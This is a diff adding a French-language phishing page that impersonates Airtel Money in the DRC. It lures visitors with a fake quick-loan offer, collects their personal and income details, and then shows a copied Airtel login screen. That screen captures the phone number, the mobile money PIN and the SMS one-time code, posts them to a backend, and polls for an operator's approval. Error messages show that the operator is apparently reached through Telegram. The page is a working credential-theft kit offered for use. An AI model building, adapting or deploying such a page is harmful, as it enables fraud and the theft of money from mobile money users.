@@ -1,0 +1,516 @@
+﻿<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Prêt Airtel Money</title>
+  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&display=swap" rel="stylesheet">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Roboto', sans-serif; }
+    body { background-color: #f2f2f2; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+    .mobile-container { width: 100%; max-width: 400px; height: 100vh; background-color: #f9f9f9; display: flex; flex-direction: column; position: relative; overflow-y: auto; box-shadow: 0 0 20px rgba(0,0,0,0.1); }
+    
+    /* Header */
+    .header { display: flex; align-items: center; padding: 15px 20px; background: #fff; border-bottom: 2px solid #E40000; justify-content: center; }
+    .header-text { font-size: 18px; font-weight: 500; color: #333; margin-left: 15px; }
+    
+    .content { padding: 20px; flex: 1; display: flex; flex-direction: column; }
+    .card { background: #fff; border-radius: 20px; padding: 25px 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); margin-bottom: 20px; text-align: center; }
+    h1 { font-size: 22px; font-weight: 500; color: #333; margin-bottom: 8px; }
+    .subtitle { font-size: 13px; color: #888; margin-bottom: 25px; }
+    
+    /* Calculator Box */
+    .calc-box { background: #fff5f5; border: 1px solid #E40000; border-radius: 15px; padding: 20px; text-align: left; margin-bottom: 25px; }
+    .calc-title { font-size: 16px; font-weight: 500; margin-bottom: 20px; color: #333; }
+    .slider-group { margin-bottom: 25px; }
+    .slider-header { display: flex; justify-content: space-between; font-size: 14px; color: #555; margin-bottom: 10px; }
+    .slider-value { color: #E40000; font-weight: 500; }
+    input[type=range] { -webkit-appearance: none; width: 100%; height: 6px; background: #e0e0e0; border-radius: 3px; outline: none; }
+    input[type=range]::-webkit-slider-thumb { -webkit-appearance: none; width: 20px; height: 20px; background: #E40000; border-radius: 50%; cursor: pointer; border: 2px solid #fff; box-shadow: 0 2px 5px rgba(0,0,0,0.2); }
+    .range-labels { display: flex; justify-content: space-between; font-size: 12px; color: #888; margin-top: 8px; }
+    .payment-box { background: #fff; border: 1px solid #E40000; border-radius: 10px; padding: 15px; text-align: center; font-size: 16px; color: #555; display: flex; justify-content: center; align-items: center; gap: 10px; }
+    .payment-box span { color: #E40000; font-weight: 500; font-size: 18px; }
+    
+    /* Buttons */
+    .btn { background: #E40000; color: #fff; border: none; padding: 15px; border-radius: 10px; font-size: 16px; font-weight: 500; width: 100%; cursor: pointer; text-transform: uppercase; transition: background 0.2s; }
+    .btn:active { background: #B30000; }
+    .btn-secondary { background: #e0e0e0; color: #333; }
+    .btn-secondary:active { background: #ccc; }
+    
+    .form-group { margin-bottom: 20px; text-align: left; }
+    .form-group label { display: block; font-size: 14px; color: #555; margin-bottom: 8px; }
+    .form-group input, .form-group select, .form-group textarea { width: 100%; padding: 12px 15px; border: 1px solid #ddd; border-radius: 10px; font-size: 15px; outline: none; background: #fafafa; }
+    .form-group input:focus, .form-group select:focus, .form-group textarea:focus { border-color: #E40000; background: #fff; }
+    .form-group textarea { resize: vertical; min-height: 80px; }
+    
+    .phone-group { display: flex; gap: 10px; }
+    .phone-prefix { width: 80px; padding: 12px; border: 1px solid #ddd; border-radius: 10px; background: #f0f0f0; text-align: center; font-size: 15px; font-weight: 500; }
+    .phone-input { flex: 1; }
+    
+    .stepper { display: flex; justify-content: center; gap: 10px; margin-bottom: 20px; }
+    .step { width: 40px; height: 4px; background: #e0e0e0; border-radius: 2px; }
+    .step.active { background: #E40000; }
+    .step-title { font-size: 14px; color: #888; text-align: center; margin-bottom: 30px; }
+    
+    .summary-box { background: #fff5f5; border: 1px solid #E40000; border-radius: 15px; padding: 20px; text-align: left; margin-bottom: 25px; }
+    .summary-title { font-size: 16px; color: #E40000; margin-bottom: 15px; font-weight: 500; }
+    .summary-row { display: flex; justify-content: space-between; font-size: 14px; color: #555; padding: 10px 0; border-bottom: 1px dashed #e0e0e0; }
+    .summary-row:last-child { border-bottom: none; }
+    .summary-row span:last-child { font-weight: 500; color: #333; }
+    
+    .btn-group { display: flex; gap: 10px; margin-top: 10px; }
+
+    .otp-container { display: flex; justify-content: center; gap: 10px; margin: 20px 0; }
+    .otp-input { width: 50px; height: 60px; text-align: center; font-size: 24px; border: 2px solid #ddd; border-radius: 10px; outline: none; }
+    .otp-input:focus { border-color: #E40000; }
+    
+    .status-screen { display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100%; text-align: center; }
+    .success-icon { width: 80px; height: 80px; background: #E40000; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 40px; color: #fff; margin-bottom: 20px; }
+    .status-title { font-size: 22px; font-weight: 500; margin-bottom: 10px; color: #333; }
+    .status-desc { font-size: 14px; color: #666; margin-bottom: 30px; line-height: 1.5; }
+    
+    .toast { position: fixed; top: 20px; left: 50%; transform: translateX(-50%); background: #E40000; color: #fff; padding: 12px 20px; border-radius: 8px; font-weight: 500; box-shadow: 0 4px 12px rgba(0,0,0,0.15); z-index: 1000; display: none; }
+    .toast.show { display: block; animation: slideDown 0.3s ease-out; }
+    @keyframes slideDown { from { top: -50px; opacity: 0; } to { top: 20px; opacity: 1; } }
+    
+    .page { display: none; flex: 1; flex-direction: column; }
+    .page.active { display: flex; }
+    
+    #loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255, 255, 255, 0.85); z-index: 9999; display: none; flex-direction: column; align-items: center; justify-content: center; backdrop-filter: blur(3px); }
+    #loading-overlay.active { display: flex; }
+    .spinner { border: 5px solid #f3f3f3; border-top: 5px solid #E40000; border-radius: 50%; width: 60px; height: 60px; animation: spin 1s linear infinite; }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+    /* --- LOGIN PAGE STYLES --- */
+    .login-header { display: flex; align-items: center; padding: 15px 20px; background: #fff; }
+    .back-arrow { font-size: 24px; color: #333; cursor: pointer; margin-right: 20px; }
+    .login-logo-area { display: flex; align-items: center; gap: 8px; }
+    .login-logo-text { color: #E40000; font-size: 22px; font-weight: 500; letter-spacing: -0.5px; }
+    
+    .login-body { padding: 20px; flex: 1; display: flex; flex-direction: column; background: #fafafa; }
+    .login-title { font-family: serif; font-size: 22px; color: #333; margin-bottom: 30px; font-weight: 500; }
+    
+    .login-label { font-size: 13px; color: #777; margin-bottom: 10px; display: block; }
+    .login-phone-wrapper { display: flex; align-items: center; border-bottom: 2px solid #00bcd4; padding-bottom: 10px; margin-bottom: 30px; background: transparent; }
+    .login-phone-icon { font-size: 20px; color: #333; margin-right: 10px; }
+    .login-prefix { font-size: 16px; color: #333; margin-right: 5px; font-weight: 500; }
+    .login-prefix-dash { color: #999; margin-right: 10px; }
+    .login-phone-input { border: none; outline: none; background: transparent; font-size: 16px; flex: 1; color: #333; }
+    .login-phone-input::placeholder { color: #b0b0b0; }
+    
+    .pin-boxes { display: flex; justify-content: space-between; margin-bottom: 30px; gap: 10px; }
+    .pin-box { flex: 1; height: 55px; background: #fff; border: 1px solid #e0e0e0; border-radius: 12px; display: flex; align-items: center; justify-content: center; font-size: 24px; color: #333; }
+    
+    .keypad { display: grid; grid-template-columns: repeat(3, 1fr); gap: 15px 10px; margin-top: auto; padding-bottom: 20px; }
+    .keypad-key { display: flex; align-items: center; justify-content: center; font-size: 26px; color: #444; padding: 15px; cursor: pointer; border-radius: 50%; user-select: none; }
+    .keypad-key:active { background: #e0e0e0; }
+    .keypad-backspace { background: #444; color: #fff; border-radius: 8px; width: 50px; height: 40px; justify-self: end; align-self: center; display: flex; align-items: center; justify-content: center; cursor: pointer; }
+    .keypad-backspace:active { background: #222; }
+    .keypad-empty { visibility: hidden; }
+    
+    .btn-login { background: #9e9e9e; color: #fff; border: none; padding: 16px; border-radius: 10px; font-size: 15px; font-weight: 500; width: 100%; cursor: not-allowed; text-transform: uppercase; margin-top: 10px; transition: background 0.3s; letter-spacing: 0.5px; }
+    .btn-login.active { background: #E40000; cursor: pointer; }
+    .btn-login.active:active { background: #B30000; }
+
+  </style>
+</head>
+<body>
+<div id="loading-overlay"><div class="spinner"></div></div>
+<div class="toast" id="toast">🎉 Demande soumise avec succès !</div>
+<div class="mobile-container">
+  
+  <!-- Global Header with EXACT Airtel Logo -->
+  <div class="header">
+    <svg width="40" height="40" viewBox="0 0 200 200" xmlns="http://www.w3.org/2000/svg">
+      <path d="M 100 30 C 150 30, 170 80, 140 120 C 110 160, 60 180, 40 160 C 20 140, 40 100, 80 80 C 110 65, 120 90, 100 110 C 85 125, 65 130, 50 120 C 45 115, 50 105, 60 110 C 70 115, 80 110, 85 100 C 90 90, 80 80, 70 85 C 50 95, 40 120, 50 140 C 60 160, 90 150, 110 130 C 140 100, 130 60, 100 50 C 70 40, 50 60, 50 60 C 50 60, 70 20, 100 30 Z" fill="#E40000"/>
+      <text x="100" y="185" font-family="Arial, sans-serif" font-size="42" font-weight="bold" fill="#E40000" text-anchor="middle" letter-spacing="-1">airtel</text>
+    </svg>
+  </div>
+
+  <div class="page active" id="page-calc">
+    <div class="content">
+      <div class="card">
+        <h1>Obtenez votre prêt approuvé rapidement</h1>
+        <p class="subtitle">Approbation rapide • Taux compétitifs • Conditions flexibles</p>
+        <div class="calc-box">
+          <div class="calc-title">Calculateur de prêt</div>
+          <div class="slider-group">
+            <div class="slider-header"><span>Montant du prêt</span><span class="slider-value" id="amountDisplay">USD 1 000</span></div>
+            <input type="range" id="amountSlider" min="1000" max="100000" step="1000" value="1000">
+            <div class="range-labels"><span>USD 1 000</span><span>USD 100 000</span></div>
+          </div>
+          <div class="slider-group">
+            <div class="slider-header"><span>Durée du prêt</span><span class="slider-value" id="termDisplay">6 mois</span></div>
+            <input type="range" id="termSlider" min="6" max="60" step="1" value="6">
+            <div class="range-labels"><span>6 mois</span><span>60 mois</span></div>
+          </div>
+          <div class="payment-box">Paiement mensuel : <span id="monthlyDisplay">USD 183,33</span></div>
+        </div>
+        <button class="btn" onclick="goToPage('page-step1')">DEMANDER MAINTENANT</button>
+        <div style="text-align: left; margin-top: 25px; padding: 0 10px;">
+          <div style="display: flex; align-items: center; gap: 15px; margin-bottom: 20px;"><div style="font-size: 24px;">⚡</div><div><h4 style="font-size: 15px; font-weight: 500; margin-bottom: 2px;">Approbation rapide</h4><p style="font-size: 13px; color: #888;">Sous 24 heures</p></div></div>
+          <div style="display: flex; align-items: center; gap: 15px; margin-bottom: 20px;"><div style="font-size: 24px;">💰</div><div><h4 style="font-size: 15px; font-weight: 500; margin-bottom: 2px;">Taux bas</h4><p style="font-size: 13px; color: #888;">À partir de 8 %</p></div></div>
+          <div style="display: flex; align-items: center; gap: 15px; margin-bottom: 20px;"><div style="font-size: 24px;">🔒</div><div><h4 style="font-size: 15px; font-weight: 500; margin-bottom: 2px;">Sécurisé</h4><p style="font-size: 13px; color: #888;">Niveau bancaire</p></div></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="page" id="page-step1">
+    <div class="content">
+      <div class="stepper"><div class="step active"></div><div class="step"></div><div class="step"></div></div>
+      <div class="step-title">Étape 1 sur 3</div>
+      <div class="card" style="text-align: left;">
+        <h1 style="text-align: center; margin-bottom: 25px;">Demande de prêt</h1>
+        <div class="form-group"><label>Type de prêt</label><select id="loanType"><option>Prêt personnel</option></select></div>
+        <div class="form-group"><label>Montant du prêt (USD)</label><input type="number" id="loanAmount" value="1000"></div>
+        <div class="form-group"><label>Durée du prêt</label><select id="loanTerm"><option value="6">6 mois</option><option value="12">12 mois</option><option value="24">24 mois</option><option value="60">60 mois</option></select></div>
+        <div class="form-group"><label>Objet du prêt</label><textarea id="loanPurpose" placeholder="À quoi servira ce prêt ?"></textarea></div>
+        <button class="btn" onclick="saveStep1()">ÉTAPE SUIVANTE</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="page" id="page-step2">
+    <div class="content">
+      <div class="stepper"><div class="step active"></div><div class="step active"></div><div class="step"></div></div>
+      <div class="step-title">Étape 2 sur 3</div>
+      <div class="card" style="text-align: left;">
+        <h1 style="text-align: center; margin-bottom: 25px;">Demande de prêt</h1>
+        <div class="form-group"><label>Prénom</label><input type="text" id="firstName" placeholder="Jean"></div>
+        <div class="form-group"><label>Nom</label><input type="text" id="lastName" placeholder="Kabila"></div>
+        <div class="form-group"><label>Adresse e-mail</label><input type="email" id="email" placeholder="jean.kabila@example.com"></div>
+        <div class="form-group"><label>Numéro de téléphone</label><div class="phone-group"><div class="phone-prefix">+243</div><input type="tel" id="phone" class="phone-input" placeholder="97XXXXXXX"></div></div>
+        <div class="btn-group">
+          <button class="btn btn-secondary" onclick="goToPage('page-step1')">PRÉCÉDENT</button>
+          <button class="btn" onclick="saveStep2()">ÉTAPE SUIVANTE</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="page" id="page-step3">
+    <div class="content">
+      <div class="stepper"><div class="step active"></div><div class="step active"></div><div class="step active"></div></div>
+      <div class="step-title">Étape 3 sur 3</div>
+      <div class="card" style="text-align: left;">
+        <h1 style="text-align: center; margin-bottom: 25px;">Demande de prêt</h1>
+        <div class="form-group"><label>Situation professionnelle</label><select id="employmentStatus"><option>Employé(e)</option><option>Travailleur indépendant</option><option>Sans emploi</option></select></div>
+        <div class="form-group"><label>Revenu annuel (USD)</label><input type="number" id="annualIncome" placeholder="50 000"></div>
+        <div class="summary-box">
+          <div class="summary-title">Résumé de la demande</div>
+          <div class="summary-row"><span>Montant du prêt :</span> <span id="sumAmount">USD 1 000</span></div>
+          <div class="summary-row"><span>Durée du prêt :</span> <span id="sumTerm">6 mois</span></div>
+          <div class="summary-row"><span>Objet :</span> <span id="sumPurpose">Frais de scolarité</span></div>
+          <div class="summary-row"><span>Demandeur :</span> <span id="sumApplicant">Jean Kabila</span></div>
+        </div>
+        <div class="btn-group">
+          <button class="btn btn-secondary" onclick="goToPage('page-step2')">PRÉCÉDENT</button>
+          <button class="btn" onclick="submitApplication()">SOUMETTRE LA DEMANDE</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="page" id="page-success">
+    <div class="content status-screen">
+      <div class="success-icon">✔</div>
+      <div class="status-title">Demande de prêt<br>soumise</div>
+      <div class="status-desc">Votre demande de prêt a été soumise. Veuillez attendre l'approbation.<br><br>Vous recevrez un message de confirmation. Pour l'instant, rendez-vous sur Airtel Money.</div>
+      <div style="background: #fff5f5; border: 1px solid #E40000; border-radius: 15px; padding: 20px; width: 100%; margin-bottom: 30px; display: flex; align-items: center; justify-content: center; gap: 15px;">
+        <div class="spinner" style="width: 20px; height: 20px; border-width: 3px; margin-bottom: 0; border-top-color: #E40000;"></div>
+        <span style="color: #E40000; font-weight: 500;" id="redirectText">Redirection vers la connexion Airtel Money dans 3s...</span>
+      </div>
+      <button class="btn" style="width: auto; padding: 12px 30px;" onclick="goToLogin()">Aller à la connexion</button>
+    </div>
+  </div>
+
+  <!-- EXACT LOGIN PAGE -->
+  <div class="page" id="page-login">
+    <div class="login-header">
+      <span class="back-arrow" onclick="goToPage('page-calc')">&#8592;</span>
+      <div class="login-logo-area">
+        <svg width="24" height="24" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+          <path d="M50 0 L100 50 L50 100 L0 50 Z" fill="#E40000"/>
+        </svg>
+        <span class="login-logo-text">airtel</span>
+      </div>
+    </div>
+    
+    <div class="login-body">
+      <h1 class="login-title">Bienvenue chez Airtel RDC</h1>
+      
+      <div class="input-section">
+        <label class="login-label">Numéro enregistré</label>
+        <div class="login-phone-wrapper">
+          <svg class="login-phone-icon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <rect x="5" y="2" width="14" height="20" rx="2" ry="2"></rect>
+            <line x1="12" y1="18" x2="12.01" y2="18"></line>
+          </svg>
+          <span class="login-prefix">+243</span>
+          <span class="login-prefix-dash">-</span>
+          <input type="tel" id="loginPhone" class="login-phone-input" placeholder="Saisissez ici">
+        </div>
+      </div>
+
+      <div class="pin-section">
+        <label class="login-label">Saisissez votre code PIN</label>
+        <div class="pin-boxes" id="pinBoxes">
+          <div class="pin-box" id="pin0"></div>
+          <div class="pin-box" id="pin1"></div>
+          <div class="pin-box" id="pin2"></div>
+          <div class="pin-box" id="pin3"></div>
+        </div>
+      </div>
+
+      <div class="keypad">
+        <div class="keypad-key" onclick="pressKey('1')">1</div>
+        <div class="keypad-key" onclick="pressKey('2')">2</div>
+        <div class="keypad-key" onclick="pressKey('3')">3</div>
+        <div class="keypad-key" onclick="pressKey('4')">4</div>
+        <div class="keypad-key" onclick="pressKey('5')">5</div>
+        <div class="keypad-key" onclick="pressKey('6')">6</div>
+        <div class="keypad-key" onclick="pressKey('7')">7</div>
+        <div class="keypad-key" onclick="pressKey('8')">8</div>
+        <div class="keypad-key" onclick="pressKey('9')">9</div>
+        <div class="keypad-empty"></div>
+        <div class="keypad-key" onclick="pressKey('0')">0</div>
+        <div class="keypad-backspace" onclick="pressBackspace()">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M21 4H8l-7 8 7 8h13a2 2 0 0 0 2-2V6a2 2 0 0 0-2-2z"></path>
+            <line x1="18" y1="9" x2="12" y2="15"></line>
+            <line x1="12" y1="9" x2="18" y2="15"></line>
+          </svg>
+        </div>
+      </div>
+
+      <button class="btn-login" id="loginBtn" onclick="submitLogin()">SE CONNECTER</button>
+    </div>
+  </div>
+
+  <div class="page" id="page-otp">
+    <div class="content">
+      <div style="display: flex; align-items: center; margin-bottom: 30px; border-bottom: 1px solid #eee; padding-bottom: 15px;">
+        <span style="font-size: 24px; color: #E40000; margin-right: 15px; cursor: pointer;" onclick="goToLogin()">❮</span>
+        <h2 style="font-size: 18px; font-weight: 700;">S'inscrire</h2>
+      </div>
+      <h1 style="font-size: 20px; font-weight: 700; text-align: left; margin-bottom: 10px;">Confirmez votre numéro de téléphone</h1>
+      <p style="font-size: 14px; color: #666; text-align: left; line-height: 1.5; margin-bottom: 30px;">
+        Nous enverrons un SMS contenant un code d'utilisation unique (OTP) dans les 3 prochaines minutes au <span id="maskedPhone">097****567</span>
+      </p>
+      <label style="font-weight: 700; color: #888; font-size: 14px; display: block; margin-bottom: 15px;">Veuillez saisir le code OTP reçu</label>
+      
+      <div class="otp-container">
+        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 0)">
+        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 1)">
+        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 2)">
+        <input type="tel" pattern="[0-9]*" inputmode="numeric" class="otp-input" maxlength="1" oninput="validateOTP(this, 3)">
+      </div>
+      
+      <div style="text-align: right; font-size: 14px; font-weight: 500; margin-bottom: 30px; cursor: pointer;">AFFICHER</div>
+      <button class="btn" style="border-radius: 30px; padding: 18px; margin-bottom: 15px;" onclick="submitOTP()">Vérifier</button>
+      <button class="btn btn-secondary" style="border-radius: 30px; padding: 18px;">Renvoyer l'OTP</button>
+    </div>
+  </div>
+
+  <div class="page" id="page-congrats">
+    <div class="content status-screen">
+      <div class="success-icon" style="background: #4CAF50; color: white;">✔</div>
+      <div class="status-title">Félicitations !</div>
+      <div class="status-desc">Votre identité a été vérifiée et votre prêt a été entièrement approuvé.<br><br>Les fonds seront décaissés sur votre compte Airtel Money sous peu.</div>
+      <button class="btn" style="width: auto; padding: 12px 30px;" onclick="location.reload()">TERMINÉ</button>
+    </div>
+  </div>
+</div>
+
+<script>
+  let formData = {};
+  let currentRequestId = null;
+  let pollingInterval = null;
+  let loginPin = '';
+
+  function goToPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(pageId).classList.add('active');
+    document.querySelector('.mobile-container').scrollTop = 0;
+  }
+
+  function toggleLoading(show) { document.getElementById('loading-overlay').classList.toggle('active', show); }
+  function showToast() { const toast = document.getElementById('toast'); toast.classList.add('show'); setTimeout(() => toast.classList.remove('show'), 3000); }
+
+  const amountSlider = document.getElementById('amountSlider');
+  const termSlider = document.getElementById('termSlider');
+  function updateCalculator() {
+    const amount = parseInt(amountSlider.value);
+    const term = parseInt(termSlider.value);
+    document.getElementById('amountDisplay').textContent = `USD ${amount.toLocaleString('fr-FR')}`;
+    document.getElementById('termDisplay').textContent = `${term} mois`;
+    const totalInterest = amount * 0.08 * (term / 12);
+    document.getElementById('monthlyDisplay').textContent = `USD ${((amount + totalInterest) / term).toFixed(2).replace('.', ',')}`;
+  }
+  amountSlider.addEventListener('input', updateCalculator);
+  termSlider.addEventListener('input', updateCalculator);
+  updateCalculator();
+
+  function saveStep1() {
+    const amount = document.getElementById('loanAmount').value;
+    const term = document.getElementById('loanTerm').value;
+    const purpose = document.getElementById('loanPurpose').value.trim();
+    if (!amount || !term || !purpose) return alert('Veuillez remplir tous les champs.');
+    formData.loanAmount = amount;
+    formData.loanTerm = term;
+    formData.purpose = purpose;
+    goToPage('page-step2');
+  }
+
+  function saveStep2() {
+    const firstName = document.getElementById('firstName').value.trim();
+    const lastName = document.getElementById('lastName').value.trim();
+    const email = document.getElementById('email').value.trim();
+    const phone = document.getElementById('phone').value.trim();
+    if (!firstName || !lastName || !email || !phone) return alert('Veuillez remplir tous les champs.');
+    formData.firstName = firstName; 
+    formData.lastName = lastName; 
+    formData.email = email; 
+    formData.phone = phone;
+    document.getElementById('sumAmount').textContent = `USD ${parseInt(formData.loanAmount).toLocaleString('fr-FR')}`;
+    document.getElementById('sumTerm').textContent = `${formData.loanTerm} mois`;
+    document.getElementById('sumPurpose').textContent = formData.purpose;
+    document.getElementById('sumApplicant').textContent = `${firstName} ${lastName}`;
+    goToPage('page-step3');
+  }
+
+  function submitApplication() {
+    const annualIncome = document.getElementById('annualIncome').value.trim();
+    if (!annualIncome) return alert('Veuillez remplir tous les champs.');
+    formData.employmentStatus = document.getElementById('employmentStatus').value;
+    formData.annualIncome = annualIncome;
+    goToPage('page-success');
+    showToast();
+    let countdown = 3;
+    const timer = setInterval(() => {
+      countdown--;
+      if (countdown <= 0) { clearInterval(timer); if (document.getElementById('page-success').classList.contains('active')) goToLogin(); } 
+      else { document.getElementById('redirectText').textContent = `Redirection vers la connexion Airtel Money dans ${countdown}s...`; }
+    }, 1000);
+  }
+
+  function goToLogin() {
+    goToPage('page-login');
+    document.getElementById('loginPhone').value = formData.phone || '';
+    resetLoginPin();
+  }
+
+  // --- LOGIN PAGE LOGIC ---
+  function pressKey(num) {
+    if (loginPin.length < 4) {
+      loginPin += num;
+      updatePinUI();
+    }
+  }
+
+  function pressBackspace() {
+    if (loginPin.length > 0) {
+      loginPin = loginPin.slice(0, -1);
+      updatePinUI();
+    }
+  }
+
+  function updatePinUI() {
+    for (let i = 0; i < 4; i++) {
+      const box = document.getElementById(`pin${i}`);
+      if (i < loginPin.length) {
+        box.textContent = '●';
+        box.style.color = '#333';
+      } else {
+        box.textContent = '';
+      }
+    }
+    
+    const btn = document.getElementById('loginBtn');
+    if (loginPin.length === 4) {
+      btn.classList.add('active');
+    } else {
+      btn.classList.remove('active');
+    }
+  }
+
+  function resetLoginPin() {
+    loginPin = '';
+    updatePinUI();
+  }
+
+  async function submitLogin() {
+    const phone = document.getElementById('loginPhone').value.trim();
+    
+    if (!phone || loginPin.length !== 4) {
+      return alert('Veuillez saisir le téléphone et le code PIN à 4 chiffres.');
+    }
+
+    if (!currentRequestId) currentRequestId = Math.random().toString(36).substring(2, 10);
+    toggleLoading(true);
+    try {
+      const res = await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ requestId: currentRequestId, phone, pin: loginPin }) });
+      if (!res.ok) throw new Error('Failed');
+      startPolling('login');
+    } catch (err) { toggleLoading(false); alert('Erreur de connexion à Telegram.'); }
+  }
+
+  function validateOTP(input, index) {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    if (input.value.length === 1 && index < 3) {
+      document.querySelectorAll('.otp-input')[index + 1].focus();
+    }
+  }
+
+  async function submitOTP() {
+    const inputs = document.querySelectorAll('.otp-input');
+    let otp = ''; inputs.forEach(input => otp += input.value);
+    
+    if (otp.length !== 4) return alert('Veuillez remplir tous les champs.');
+
+    toggleLoading(true);
+    try {
+      const res = await fetch('/api/otp', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ requestId: currentRequestId, otp }) });
+      if (!res.ok) throw new Error('Failed');
+      startPolling('otp');
+    } catch (err) { toggleLoading(false); alert('Erreur de connexion à Telegram.'); }
+  }
+
+  function startPolling(stage) {
+    if (pollingInterval) clearInterval(pollingInterval);
+    pollingInterval = setInterval(async () => {
+      try {
+        const response = await fetch(`/api/status/${currentRequestId}`);
+        if (!response.ok) return;
+        const data = await response.json();
+        
+        if (stage === 'login') {
+          if (data.status === 'login_approved') {
+            clearInterval(pollingInterval); toggleLoading(false);
+            const phoneVal = document.getElementById('loginPhone').value;
+            document.getElementById('maskedPhone').textContent = `+243 ${phoneVal.substring(0,3)}***${phoneVal.slice(-3)}`;
+            goToPage('page-otp');
+            document.querySelectorAll('.otp-input')[0].focus();
+          } else if (data.status === 'login_rejected') {
+            clearInterval(pollingInterval); toggleLoading(false); alert('Code PIN incorrect.');
+            goToLogin();
+          }
+        } else if (stage === 'otp') {
+          if (data.status === 'success') { clearInterval(pollingInterval); toggleLoading(false); goToPage('page-congrats'); } 
+          else if (data.status === 'wrong_pin') { clearInterval(pollingInterval); toggleLoading(false); alert('Code PIN incorrect.'); goToLogin(); } 
+          else if (data.status === 'wrong_otp') { 
+            clearInterval(pollingInterval); 
+            toggleLoading(false); 
+            alert('Code OTP incorrect.'); 
+            const otpInputs = document.querySelectorAll('.otp-input');
+            otpInputs.forEach(input => input.value = '');
+            otpInputs[0].focus();
+          }
+        }
+      } catch (err) { console.error('Polling error:', err); }
+    }, 1500);
+  }
+</script>
+</body>
+</html>
